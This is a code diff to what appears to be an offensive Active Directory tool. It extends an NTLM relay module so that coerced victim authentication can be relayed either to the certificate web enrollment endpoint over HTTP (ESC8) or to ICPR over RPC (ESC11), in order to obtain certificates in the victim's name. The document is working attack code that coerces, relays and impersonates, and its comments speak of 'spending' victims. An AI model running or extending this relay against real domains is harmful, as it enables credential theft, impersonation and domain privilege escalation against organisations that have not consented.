@@ -14,12 +14,15 @@ from ce2t.exceptions import CE2TError
 from ce2t.models.certificate import Disposition, EnrollmentOutcome
 from ce2t.transport.auth import CredentialMaterial
 from ce2t.transport.relay.coerce import METHODS, coerce
+from ce2t.transport.relay.icpr_enrollment import IcprEnrollment
 from ce2t.transport.relay.smb_listener import SMB_PORT, SmbRelayListener
 from ce2t.transport.relay.web_enrollment import WebEnrollment
 
 # How long the worker may outlive the relay deadline while it finishes enrolling.
 WORKER_MARGIN = 45
 COERCE_MODES = ("auto", "listen")
+# What the authentication is relayed to: /certsrv over HTTP (ESC8) or ICPR over RPC (ESC11).
+HTTP, RPC = "http", "rpc"
 DEFAULT_TIMEOUT = 120
 _EMIT_LOCK = threading.Lock()
 
@@ -48,7 +51,10 @@ class NtlmRelay:
     def run(
         self,
         *,
-        url: str,
+        url: str = "",
+        protocol: str = HTTP,
+        ca_host: str = "",
+        ca_name: str = "",
         template: str,
         csr: bytes,
         victim: str,
@@ -68,6 +74,9 @@ class NtlmRelay:
         payload = json.dumps(
             {
                 "url": url,
+                "protocol": protocol,
+                "ca_host": ca_host,
+                "ca_name": ca_name,
                 "endpoint_address": endpoint_address,
                 "template": template,
                 "csr": csr.hex(),
@@ -152,7 +161,7 @@ def relay(
     relayed = threading.Event()
     records: list[CoercionRecord] = []
     errors: list[str] = []
-    target: WebEnrollment | None = None
+    target: WebEnrollment | IcprEnrollment | None = None
     worker: threading.Thread | None = None
     bound = int(payload.get("port", SMB_PORT))
     identity = ""
@@ -168,12 +177,20 @@ def relay(
                 report(text)
 
     try:
-        url = str(payload["url"])
-        report(f"Checking {url} for NTLM")
-        target = WebEnrollment(url, address=str(payload.get("endpoint_address", "")))
-        # Established before a victim is spent: an endpoint without NTLM cannot be relayed.
-        scheme = target.negotiate()
-        report(f"{url} offers {scheme}")
+        endpoint_address = str(payload.get("endpoint_address", ""))
+        if str(payload.get("protocol", HTTP)) == RPC:
+            host = str(payload["ca_host"])
+            report(f"Resolving the ICPR endpoint of {host}")
+            target = IcprEnrollment(host, str(payload["ca_name"]), address=endpoint_address)
+            # Established before a victim is spent: an unreachable endpoint cannot be relayed to.
+            report(f"ICPR answers on {target.negotiate()}")
+        else:
+            url = str(payload["url"])
+            report(f"Checking {url} for NTLM")
+            target = WebEnrollment(url, address=endpoint_address)
+            # Established before a victim is spent: an endpoint without NTLM cannot be relayed.
+            scheme = target.negotiate()
+            report(f"{url} offers {scheme}")
         _, bound = listener.bind()
         report(f"Listening on {address}:{bound}")
         timeout = float(payload.get("timeout", DEFAULT_TIMEOUT))
